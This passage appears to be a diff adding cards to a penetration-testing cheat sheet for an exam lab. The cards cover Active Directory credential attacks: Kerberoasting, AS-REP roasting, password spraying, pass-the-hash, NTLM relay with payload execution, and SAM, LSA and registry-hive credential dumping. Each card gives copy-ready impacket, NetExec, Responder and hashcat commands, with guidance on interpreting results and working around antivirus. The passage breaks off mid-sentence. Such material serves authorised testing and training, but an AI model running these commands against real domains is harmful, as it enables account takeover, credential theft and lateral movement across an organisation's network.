+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "Rubeus",
+    "url": "https://github.com/GhostPack/Rubeus"
+   },
+   {
+    "label": "targetedKerberoast",
+    "url": "https://github.com/ShutdownRepo/targetedKerberoast"
+   },
+   {
+    "label": "hashcat",
+    "url": "https://github.com/hashcat/hashcat"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Kerberoasting and ASREPRoasting",
+    "url": "https://medium.com/@odinscode/attacking-active-directory-part-2-exploring-kerberoasting-and-asreproasting-1c184629535c"
+   },
+   {
+    "label": "AD Attack Lab: Kerberoast + BloodHound",
+    "url": "https://medium.com/@shourya.kakkar/building-an-active-directory-attack-lab-kerberoasting-bloodhound-credential-guard-a-hands-on-e7c5db1e7cdd"
+   },
+   {
+    "label": "Deep Dive into Kerberoasting",
+    "url": "https://www.hackingarticles.in/deep-dive-into-kerberoasting-attack/"
+   },
+   {
+    "label": "Kerberoasting (ired.team)",
+    "url": "https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/t1208-kerberoasting"
+   }
+  ],
+  "scope": "domain",
+  "kind": "check",
+  "objective": "Establish whether this domain has service accounts with SPNs whose passwords you can crack offline.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A validated domain credential - Kerberoasting needs one, unlike AS-REP roasting",
+    "need": "cred"
+   },
+   {
+    "text": "Clock within five minutes of the DC and the domain name resolvable",
+    "need": "dc"
+   }
+  ],
+  "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, then writes one $krb5tgs$23$... line per account into kerberoast.txt. With no roastable accounts it prints the header and nothing else. hashcat ends with Status: Cracked and the plaintext appended to the hash line, or Status: Exhausted.",
+  "interpretation": "GetUserSPNs lists SPNs on user accounts only, and that restriction is the whole point: machine account passwords are 120 random characters and roasting them is pointless, while a human-chosen service account password is crackable. A registered SPN proves the SPN exists in the directory, not that the service is running or reachable. Exhausted is a genuine result rather than a failure: the password is not in your wordlist, and on the exam that usually means roasting is not the intended path, so do not sit on a rules run while hosts go untouched. KRB_AP_ERR_SKEW means your clock is off the DC; KDC_ERR_S_PRINCIPAL_UNKNOWN usually means a wrong domain name or a DC you cannot resolve by name - both are setup problems, not findings. -request is what actually fetches the tickets, and without -outputfile the hashes go to stdout where you will lose them. A cracked service account password is not the end of the task: spray it, mark it owned and re-query the graph, because it may be admin nowhere, or it may be in Domain Admins.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hashes obtained and at least one cracked - take the new credential back through the new-credential loop"
+   },
+   {
+    "set": "done_none",
+    "when": "Command ran cleanly and no user account carries an SPN - this domain has nothing to roast, COMPLETE"
+   },
+   {
+    "set": "review",
+    "when": "Hashes obtained but the wordlist exhausted - keep them, run a rules pass in the background, and work another path meanwhile"
+   },
+   {
+    "set": "blocked",
+    "when": "KRB_AP_ERR_SKEW, principal-unknown, or the credential is rejected - fix time sync, name resolution and the credential first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "explanation": "The same crack with a rule set, which mutates each wordlist entry",
+    "note": "Run this after the plain pass has exhausted, not instead of it, and leave it in another terminal rather than waiting on it."
+   },
+   {
+    "cmd": "john --format=krb5tgs --wordlist=/usr/share/wordlists/rockyou.txt kerberoast.txt",
+    "explanation": "John with the krb5tgs format, if you prefer it or hashcat has no usable device"
+   },
+   {
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -request -outputfile kerberoast.txt && hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt --force -o cracked.txt 2>/dev/null; echo '=== CRACKED ===' && cat cracked.txt 2>/dev/null",
+    "explanation": "Request and crack in one pipeline, so cracking starts while you work elsewhere",
+    "note": "Errors are redirected away and --force suppresses hashcat's device warnings, so an empty cracked.txt here can mean the request failed rather than the password held. Check kerberoast.txt exists and has content."
+   },
+   {
+    "cmd": "nxc_plus -t $DC_IP -u user -p 'password' -d domain.local",
+    "explanation": "nxc_plus runs Kerberoasting, AS-REP roasting and the delegation check together from one domain credential",
+    "note": "nxc_plus is your own wrapper, not a stock Kali package — see its own card. Everything in the preferred path above is stock."
+   }
+  ]
+ },
+ {
+  "id": "v3-ad-4",
+  "phase": "AD Set: Credential Attacks",
+  "title": "AS-REP Roasting",
+  "description": "Accounts with Kerberos pre-auth disabled can be attacked without credentials. Request AS-REP tickets and crack offline.",
+  "commands": [
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users-export users.txt",
+    "explanation": "Writes every domain user to users.txt — paste it into the Loot spray list too, so the vault keeps the accounts you have no credential for"
+   },
+   {
+    "cmd": "impacket-GetNPUsers domain.local/ -dc-ip $DC_IP -usersfile users.txt -no-pass -format hashcat -outputfile asrep.txt",
+    "explanation": "No credential needed - just names. -format hashcat matters, because the default output will not load into hashcat",
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+   },
+   {
+    "cmd": "hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Mode 18200 is AS-REP. This is not the same mode as Kerberoasting, which is 13100"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "Rubeus",
+    "url": "https://github.com/GhostPack/Rubeus"
+   },
+   {
+    "label": "hashcat",
+    "url": "https://github.com/hashcat/hashcat"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Kerberoasting and ASREPRoasting",
+    "url": "https://medium.com/@odinscode/attacking-active-directory-part-2-exploring-kerberoasting-and-asreproasting-1c184629535c"
+   },
+   {
+    "label": "AS-REP Roasting",
+    "url": "https://www.hackingarticles.in/as-rep-roasting/"
+   },
+   {
+    "label": "AS-REP Roasting w/ Rubeus + Hashcat",
+    "url": "https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/as-rep-roasting-using-rubeus-and-hashcat"
+   }
+  ],
+  "scope": "domain",
+  "kind": "check",
+  "objective": "Establish whether any domain account has Kerberos pre-authentication disabled, which hands you a crackable hash with no credential at all.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "DC reachable by name and your clock synced with it",
+    "need": "dc"
+   },
+   {
+    "text": "users.txt present — build it on the Loot page under Export for spraying"
+   }
+  ],
+  "expected": "For each name you get either a $krb5asrep$23$user@DOMAIN:... line, or \"User <name> doesn't have UF_DONT_REQUIRE_PREAUTH set\". Names that do not exist report KDC_ERR_C_PRINCIPAL_UNKNOWN. hashcat ends Cracked or Exhausted.",
+  "interpretation": "Mixing up the two Kerberos modes is the standard waste of time here: AS-REP hashes are 18200, Kerberoast hashes are 13100, and feeding one to the other gives a line-length error that looks like a corrupt file. The unauthenticated run needs no credential, so it is safe and cheap to do early, and its error lines are a free username validator: principal-unknown means the name does not exist, while \"doesn't have UF_DONT_REQUIRE_PREAUTH set\" confirms a real account. Note the argument shapes differ between the two commands - domain.local/ with a trailing slash and no user for the unauthenticated run, domain.local/user:password for the credentialed one - and dropping that slash breaks the first. Accounts with pre-authentication disabled are rare and deliberate, so most domains return nothing here, and that is a complete finding rather than a failed check. If you do get a hash, it is only as good as the password behind it; an exhausted wordlist leaves you with a hash you cannot use for anything, since AS-REP material cannot be passed or relayed.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "AS-REP hash obtained and cracked - run the new credential through the new-credential loop"
+   },
+   {
+    "set": "done_none",
+    "when": "Every name answered and all of them have pre-authentication enabled - COMPLETE, nothing to roast this way"
+   },
+   {
+    "set": "review",
+    "when": "Hash obtained but not cracked - keep it, and re-run the credentialed version once you hold any domain credential"
+   },
+   {
+    "set": "blocked",
+    "when": "Clock skew, the DC unreachable by name, or an empty users.txt - fix those before concluding anything"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-GetNPUsers domain.local/user:password -dc-ip $DC_IP -request",
+    "explanation": "The credentialed version: it enumerates candidate accounts from the directory instead of from your list",
+    "note": "Use this in place of the users.txt run once you hold any domain credential - it covers accounts your name list never guessed."
+   }
+  ]
+ },
+ {
+  "id": "v3-ad-5",
+  "phase": "AD Set: Credential Attacks",
+  "title": "Password spraying",
+  "description": "Try common passwords against all domain users. Check lockout policy first! One or two passwords at a time.",
+  "commands": [
+   {
+    "cmd": "nxc smb $DC_IP -u 'user' -p 'password' --pass-pol",
+    "explanation": "Read the domain password policy. Everything else on this card waits on this output"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u users.txt -p 'Password123!' -d domain.local --continue-on-success",
+    "explanation": "One password against every name in users.txt. --continue-on-success is required, or nxc stops at the first valid pair",
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "kerbrute",
+    "url": "https://github.com/ropnop/kerbrute"
+   },
+   {
+    "label": "SecLists",
+    "url": "https://github.com/danielmiessler/SecLists"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Password Spraying Attack Guide",
+    "url": "https://www.hackingarticles.in/comprehensive-guide-on-password-spraying-attack/"
+   }
+  ],
+  "scope": "domain",
+  "kind": "check",
+  "objective": "Find out whether any domain account uses a guessable password, without locking out the accounts you depend on.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Lockout policy read FIRST. Do not run any spray until the threshold, the observation window and the reset counter are in front of you",
+    "need": "dc"
+   },
+   {
+    "text": "A validated credential to read the policy with",
+    "need": "cred"
+   },
+   {
+    "text": "users.txt present — build it on the Loot page under Export for spraying"
+   }
+  ],
+  "expected": "--pass-pol prints Minimum password length, Password history, Lockout threshold, Lockout observation window and Reset account lockout counter. A spray prints one line per user: a plus marker and the username for a valid pair, STATUS_LOGON_FAILURE for a wrong password, STATUS_ACCOUNT_LOCKED_OUT for an account you have just broken.",
+  "interpretation": "Read the threshold literally before anything else. A lockout threshold of 0 means lockout is disabled and you can spray freely; any non-zero value is a hard budget of that many failures per account within the observation window, and each spray spends exactly one. With a threshold of 5, three attempts is a sane ceiling, and then you wait out the observation window - that window is the period over which failures are counted, so waiting really does reset the counter and is a legitimate tactic rather than a formality. The thing that can end your attempt outright is locking the one credential you were issued: that account is almost certainly in users.txt and a spray will burn its attempts along with everyone else's. Take it out of the list, or spend its attempts knowingly. One password against many accounts is the safe shape and is all this card does; many passwords against one account is not, and no amount of --continue-on-success makes it safe. Two success variants are easy to misread: STATUS_PASSWORD_MUST_CHANGE and STATUS_ACCOUNT_RESTRICTION both mean the password is correct and only the logon path is restricted, so record them as hits. Finally, the three candidate passwords here are patterns, not facts about this domain - anything you have actually seen in a share, a script, a policy or a comment beats a guess, and the password policy you just read tells you which guesses are even possible.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A valid user and password pair - stop spraying and take it through the new-credential loop"
+   },
+   {
+    "set": "done_none",
+    "when": "Policy read, one or two passwords tried against the full list, every attempt refused cleanly - COMPLETE for those passwords; do not escalate to a wordlist"
+   },
+   {
+    "set": "review",
+    "when": "Lockout policy could not be read - do not spray at all until you know the threshold"
+   },
+   {
+    "set": "blocked",
+    "when": "STATUS_ACCOUNT_LOCKED_OUT seen - stop immediately, note which accounts, and wait out the reset before touching authentication again"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $DC_IP -u users.txt -p 'Season2024!' -d domain.local --continue-on-success",
+    "explanation": "Season plus year, a common corporate pattern",
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u users.txt -p 'CompanyName1!' -d domain.local --continue-on-success",
+    "explanation": "Company name plus a digit, another common pattern",
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+   },
+   {
+    "cmd": "kerbrute passwordspray -d domain.local users.txt 'Password123!' --dc $DC_IP",
+    "explanation": "Spray over Kerberos pre-authentication rather than SMB logons",
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+   }
+  ]
+ },
+ {
+  "id": "v3-ad-6",
+  "phase": "AD Set: Credential Attacks",
+  "title": "Pass-the-hash & hash cracking",
+  "description": "NTLM hashes don't need cracking — pass them directly. If you do crack, use hashcat with rules.",
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' --local-auth",
+    "explanation": "For a hash out of a SAM dump — a LOCAL account. Set the hash as your active credential in Loot and the engine turns -p into -H for you"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
+    "explanation": "For a DOMAIN account hash. Using this form with a local account fails as though the hash were wrong, which is the usual confusion on this card"
+   },
+   {
+    "cmd": "impacket-psexec domain.local/user:password@$IP",
+    "explanation": "SYSTEM shell with the hash. With a hash-type credential active the engine rewrites this to -hashes :NT automatically"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "hashcat",
+    "url": "https://github.com/hashcat/hashcat"
+   },
+   {
+    "label": "evil-winrm",
+    "url": "https://github.com/Hackplayers/evil-winrm"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: AD & Pivoting",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-active-directory-and-pivoting-cheat-sheet-af42c46fd67b"
+   },
+   {
+    "label": "Lateral Movement: Pass the Hash",
+    "url": "https://www.hackingarticles.in/lateral-movement-pass-the-hash-attack/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether an NT hash you hold authenticates as that user, and on which host, without cracking it first.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A 32-hex NT hash from a SAM, LSA or registry dump",
+    "need": "cred"
+   },
+   {
+    "text": "A chosen target host. Every command here is host-specific, which is why they use $IP and not $DC_IP",
+    "need": "target"
+   }
+  ],
+  "expected": "nxc prints a plus marker with the domain and account for a hash that authenticates, and appends (Pwn3d!) where that account is a local admin. A rejected hash gives STATUS_LOGON_FAILURE immediately.",
+  "interpretation": "Only the NT half is usable. Where a tool wants the full LM:NT pair, the LM field is padding, so the empty value before the colon is correct rather than a typo. This is NTLM authentication, so it fails wherever NTLM is disabled or only Kerberos is accepted, and the symptom is an immediate rejection of a hash you know is good. The most common mix-up on this card is hash type: a 32-hex NT hash can be passed, while anything shaped like user::DOMAIN:challenge:response captured from Responder is an NTLMv2 response and can only be cracked or relayed - it will never pass. Set the hash as the active credential in Loot rather than pasting it into the command: the substitution engine converts -p to -H for nxc and to -hashes :NT for impacket, which is what the LM:NT padding question is really about. Account scope is the second trap: a local account's hash must be used with local authentication, and passing it with -d domain.local fails as though the hash were wrong. Access level differs by tool, so choose deliberately: psexec needs local admin because it writes to ADMIN$ and creates a service, and gives you SYSTEM; evil-winrm gives the user's own context and will work for a non-admin in the right group. If nxc validates the hash but psexec fails, suspect AV on the dropped service binary rather than authentication, and try another execution method on the lateral-movement card.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hash authenticates and you have a shell - record the access level and keep the hash in Loot"
+   },
+   {
+    "set": "done_none",
+    "when": "Hash tested against every host in scope and refused everywhere - that account is not useful here; keep the hash in case you reach a host where it is"
+   },
+   {
+    "set": "review",
+    "when": "Hash validates but every execution method fails - likely AV or no admin rights on this host; try another method or a host where it shows (Pwn3d!)"
+   },
+   {
+    "set": "blocked",
+    "when": "NTLM refused outright, or what you hold is an NTLMv2 response rather than an NT hash - crack or relay it instead"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "evil-winrm -i $IP -u user -H '<NTLM_HASH>'",
+    "explanation": "WinRM shell with the hash, in the user's own context rather than SYSTEM",
+    "note": "Needs 5985 open and the account in Remote Management Users or the local Administrators group."
+   },
+   {
+    "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "explanation": "Crack the NT hash instead of passing it",
+    "note": "A different workflow. Mode 1000 is NTLM. You do not need the plaintext to authenticate - crack only when you need the password itself, for a web login, a service, or reuse outside the domain."
+   }
+  ],
+  "conditional": {
+   "when": "you hold an NT hash rather than a password - passing it and cracking it are different workflows, and this card is the first one"
+  }
+ },
+ {
+  "id": "v3-ad-6a",
+  "phase": "AD Set: Credential Attacks",
+  "title": "NTLM relay attacks",
+  "description": "If SMB signing is disabled (common on non-DC machines), relay captured NTLM authentication to other hosts.",
+  "commands": [
+   {
+    "cmd": "nxc smb $SUBNET --gen-relay-list targets.txt",
+    "explanation": "Build the target list: hosts where SMB signing is not required. No signing-disabled hosts means no relay"
+   },
+   {
+    "cmd": "sudo responder -I tun0 -dwv",
+    "explanation": "Start Responder to see what authenticates to you and with which account"
+   },
+   {
+    "cmd": "impacket-ntlmrelayx -tf targets.txt -smb2support",
+    "explanation": "Relay a captured authentication at the listed targets and dump their SAM where the account has the rights"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Responder",
+    "url": "https://github.com/lgandx/Responder"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "mitm6",
+    "url": "https://github.com/dirkjanm/mitm6"
+   }
+  ],
+  "guides": [
+   {
+    "label": "NTLM Relay (The Hacker Recipes)",
+    "url": "https://thehacker.recipes/ad/movement/ntlm/relay"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether you can replay an authentication you capture at another host as that user, instead of cracking it.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "At least one relay target - a host where SMB signing is not required. Domain Controllers require it, so they are never targets",
+    "need": "hosts"
+   },
+   {
+    "text": "A trigger: something has to authenticate to you. With nothing to force it, Responder sits idle for hours"
+   },
+   {
+    "text": "Edit the 10.10.10.0/24 in the first command to the range you are actually allowed to touch",
+    "need": "target"
+   }
+  ],
+  "expected": "--gen-relay-list writes one IP per line for hosts with signing not required. Responder prints its interface and the servers it started, then a block per captured authentication naming the account. ntlmrelayx prints \"Authenticating against smb://...\" and then either a dumped SAM table or an explicit access-denied for that account on that target.",
+  "interpretation": "The first practical problem is a port conflict: Responder and ntlmrelayx both want 445 and 80, so started as written one of them cannot bind. For relaying, Responder's own SMB and HTTP servers have to be off in its configuration, otherwise Responder answers the authentication itself and you end up with a hash where you wanted a relay. That distinction matters downstream too - a captured NTLMv2 hash goes to hashcat, a relayed authentication goes at a target, and they are not interchangeable. Relaying an authentication back to the host it came from does not work, so your target list must contain other hosts. Even a successful relay only achieves something if the relayed account has rights on the target: a plain domain user relayed at a workstation where it is not admin authenticates fine and dumps nothing, which reads like failure but is actually a rights answer about that account. Signing is required by default on Domain Controllers, which is why the relay list will never include the DC. The honest exam failure mode here is time: if nothing authenticates to you in a few minutes and you have no way to force it, this is not the path, and sitting on Responder is the most expensive way to find that out.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Relay landed - hashes dumped or a payload executed on a target. Feed everything into the new-credential loop"
+   },
+   {
+    "set": "done_none",
+    "when": "Relay list built, Responder ran, and nothing on the network authenticated to you - no relay opportunity here, COMPLETE"
+   },
+   {
+    "set": "review",
+    "when": "Authentication captured but the relay produced nothing - check the Responder port conflict, signing on the target, and whether that account has rights there"
+   },
+   {
+    "set": "blocked",
+    "when": "Every candidate host requires signing, or you cannot bind 445 and 80 locally"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-ntlmrelayx -tf targets.txt -smb2support -e shell.exe",
+    "explanation": "Relay and run a payload on the target instead of dumping",
+    "note": "shell.exe must exist in your working directory, and an unmodified payload will be caught by AV on most current targets."
+   },
+   {
+    "cmd": "impacket-ntlmrelayx -tf targets.txt -smb2support --delegate-access",
+    "explanation": "Relay into a resource-based constrained delegation setup",
+    "note": "This writes to the directory rather than only reading it, so it changes the domain. Understand the whole chain before running it."
+   }
+  ],
+  "conditional": {
+   "when": "you have at least one host where SMB signing is not required, and something on the network can be made to authenticate to you"
+  }
+ },
+ {
+  "id": "v3-ad-6b",
+  "phase": "AD Set: Credential Attacks",
+  "title": "Credential dumping from compromised hosts",
+  "description": "Once you have admin on ANY AD machine, dump everything. SAM for local hashes, LSA for service account creds, cached domain creds.",
+  "commands": [
+   {
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP",
+    "explanation": "One command for all three stores: SAM hashes, cached domain credentials and LSA secrets. Start here and only narrow if it fails",
+    "note": "Credentials dumped here are LOCAL to this host. Spray them with --local-auth as well as domain auth — password reuse across local Administrator accounts is a common lateral path, and a plain domain spray silently misses it."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "pypykatz",
+    "url": "https://github.com/skelsec/pypykatz"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "LaZagne",
+    "url": "https://github.com/AlessandroZ/LaZagne"
+   }
+  ],
+  "kind": "check",
+  "objective": "Convert admin access on one host into every credential that host stores, so the next host becomes reachable.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Local admin or SYSTEM on the target. Every command on this card fails without it",
+    "need": "root"
+   },
+   {
+    "text": "A working credential for that admin account",
+    "need": "cred"
+   },
+   {
+    "text": "A chosen host - this is a host action, so $IP rather than $DC_IP",
+    "need": "target"
+   }
+  ],
+  "expected": "secretsdump prints its sections in order: local SAM hashes as user:rid:lm:nt, then cached domain logon information as $DCC2$ lines, then LSA secrets including DPAPI keys and any stored service account credential. Without admin rights the run stops at STATUS_ACCESS_DENIED and prints nothing else.",
+  "interpretation": "Three kinds of output with three different uses, and conflating them costs hours. A 32-hex SAM NT hash can be passed directly at other hosts. An LSA secret is occasionally a cleartext service account password, which is the single best thing this card can give you. The $DCC2$ cached domain credentials cannot be passed or relayed at all - they are only crackable, slowly, and on the exam they are almost never worth the GPU time, so do not queue them up and wait. Everything here requires local admin on the target: without it the run ends at STATUS_ACCESS_DENIED, which is a rights answer rather than a reason to try the next tool in the list. Remote dumping creates a service and reads the registry over SMB, so it is noisy and can be flagged, and a run that dies partway still leaves you whatever sections completed. Note what is absent: none of these commands read LSASS, so they will not give you a logged-on user's plaintext or in-memory tickets - that is the mimikatz route on the post-exploitation card, and it is the one AV actually fights you over. Every hash and password that falls out of this goes straight back through the new-credential loop.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hashes or a cleartext credential recovered - spray each one and re-query the graph"
+   },
+   {
+    "set": "done_none",
+    "when": "Dump completed and the host holds only built-in accounts with nothing reusable - a real result, record it and move on"
+   },
+   {
+    "set": "review",
+    "when": "Dump partial, or sections missing because the run died - re-run, or use the hive route, before treating the host as empty"
+   },
+   {
+    "set": "blocked",
+    "when": "STATUS_ACCESS_DENIED - you do not have local admin on this host. Escalate first; no other tool here will do better"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --sam",
+    "explanation": "SAM only, through NetExec - local account NT hashes"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --lsa",
+    "explanation": "LSA secrets only. This is where a service account's cleartext password turns up when one is stored"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM sys.bak && reg save HKLM\\SECURITY sec.bak",
+    "explanation": "[WIN] Save the hives on the target itself, for when remote dumping is blocked",
+    "note": "Needs an elevated shell on the host; the SAM and SECURITY hives cannot be read otherwise. Exfiltrate all three .bak files, then extract on Kali."
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak -security sec.bak LOCAL",
+    "explanation": "Extract every hash from the saved hives, entirely offline on Kali"
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-postwin",
+  "phase": "AD Set: Windows Post-Exploitation",
+  "title": "Windows post-exploit — dump creds, check domain, pivot",
+  "description": "After getting SYSTEM/admin on a Windows box in the AD set: dump local hashes, grab stored creds, find domain info, then move laterally. Every credential goes into Loot.",
+  "commands": [
+   {
+    "cmd": "impacket-secretsdump ./user:'password'@$IP",
+    "explanation": "SAM, LSA and cached domain credentials in one pass. The ./ prefix means local authentication, not domain"
+   },
+   {
+    "cmd": "cmdkey /list",
+    "explanation": "[WIN] Stored credentials from Credential Manager, which sometimes hold a plaintext domain password"
+   },
+   {
+    "cmd": "systeminfo | findstr /i \"domain\"",
+    "explanation": "[WIN] The deciding question: WORKGROUP means standalone, anything else means you are in the AD workflow"
+   },
+   {
+    "cmd": "nltest /dsgetdc:domain.local",
+    "explanation": "[WIN] Confirms the domain is real and names the DC. An error here contradicts a domain-looking systeminfo line"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hash Format Reference",
+    "url": "https://claude.ai/artifact/RqCuPAD7DEThw8bKorjRPG"
+   },
+   {
+    "label": "hashcat example hashes",
+    "url": "https://hashcat.net/wiki/doku.php?id=example_hashes"
+   }
+  ],
+  "tools": [
+   "mimikatz",
+   "impacket-secretsdump",
+   "impacket-psexec",
+   "evil-winrm"
+  ],
+  "guides": [
+   {
+    "title": "./ vs domain.local/ — which prefix?",
+    "text": "SAM hashes are LOCAL accounts — always use ./user to authenticate. If secretsdump or mimikatz finds DOMAIN creds (logonpasswords output shows a domain), switch to AD Set workflow and use domain.local/user format."
+   },
+   {
+    "title": "Is this box domain-joined?",
+    "text": "Run: systeminfo | findstr /i 'domain' — if it shows a real domain (not WORKGROUP), this machine is in AD. Run nltest /dsgetdc: to find the DC. Any domain creds you find here let you pivot to the AD Set."
+   },
+   {
+    "title": "SYSTEM shell required for mimikatz",
+    "text": "privilege::debug fails from a normal cmd (even admin via RDP). Use impacket-psexec for SYSTEM shell first, then upload mimikatz."
+   },
+   {
+    "title": "Quoting passwords with ! in zsh",
+    "text": "zsh treats ! as history expansion. Wrap the whole argument in single quotes: impacket-psexec './user:P@ss!@10.10.10.1'"
+   }
+  ],
+  "kind": "check",
+  "objective": "Harvest every credential a compromised Windows host holds, and establish whether it is domain-joined so you know which workflow you are in.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Local admin or SYSTEM on the host. Everything on this card depends on it",
+    "need": "root"
+   },
+   {
+    "text": "A credential for that account",
+    "need": "cred"
+   },
+   {
+    "text": "A chosen host - these are host actions, so $IP",
+    "need": "target"
+   }
+  ],
+  "expected": "secretsdump prints SAM hashes as user:rid:lm:nt, then cached domain credentials as $DCC2$ lines, then LSA secrets. cmdkey /list prints each stored credential's target and type, or states there are no stored credentials. The systeminfo line shows WORKGROUP or a real domain name. nltest returns the DC name and site, or ERROR_NO_SUCH_DOMAIN.",
+  "interpretation": "The ./ prefix is local authentication: present a local account with a domain prefix and you get a logon failure that reads exactly like a wrong password. On the privilege question, be more precise than the blanket rule. lsadump::sam reads the locked SAM hive and genuinely does need SYSTEM. privilege::debug and sekurlsa::logonpasswords need SeDebugPrivilege, which a local administrator holds from an elevated, high-integrity prompt - the claim that mimikatz always needs SYSTEM is true of a non-elevated admin shell, which is what you get by default over RDP, and that is where the confusion comes from. When LSASS access does fail, mimikatz reports an acquireLSA handle-on-memory error rather than printing nothing, so the error text tells you which problem you have. The more likely obstacle is AV: mimikatz.exe is among the most heavily signatured binaries in existence and is routinely deleted on write or on execution, so a file that vanishes is the expected failure and not a transfer fault - fall back to the remote dump or the saved-hive route, neither of which touches LSASS. That also marks the boundary of what this card can get you: only the LSASS commands reach a logged-on domain user's in-memory material, which is precisely why 